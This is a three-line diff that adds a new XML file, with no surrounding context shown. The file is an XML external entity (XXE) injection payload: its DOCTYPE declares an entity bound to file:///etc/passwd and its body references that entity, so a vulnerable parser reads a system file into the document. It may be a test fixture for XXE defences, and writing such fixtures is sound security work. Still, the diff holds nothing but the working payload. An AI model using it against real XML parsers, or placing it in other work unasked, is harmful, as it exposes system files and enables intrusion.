@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE c [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+<c>&x;</c>
